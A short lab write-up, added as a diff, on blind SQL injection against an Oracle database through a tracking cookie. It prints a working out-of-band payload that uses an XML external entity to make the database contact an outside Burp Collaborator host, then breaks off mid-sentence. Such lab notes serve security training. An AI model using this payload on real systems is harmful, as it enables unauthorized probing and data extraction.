@@ -1,0 +1,19 @@
+---
+topic: SQL injection
+level: Practitioner
+time_spent: 15 mins
+Database type: Oracle
+---
+**Vulnerability:** 
+This lab contains a blind SQL injection vulnerability. The application uses a tracking cookie for analytics, and performs a SQL query containing the value of the submitted cookie.
+
+**Payload:**
+```
+' ||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://bapq9a1auoib4uo4wi3apq84hvnmbcz1.oastify.com"> %remote;]>'),'/l') FROM dual)--
+```
+
+- This payload gave a character limit error and we got the internal server error so we encoded it.
+
+![](Blind%20SQL%20injection%20with%20out-of-band%20interaction.md_Attachments/-20261130.png)
+
+- Used the burp collaba
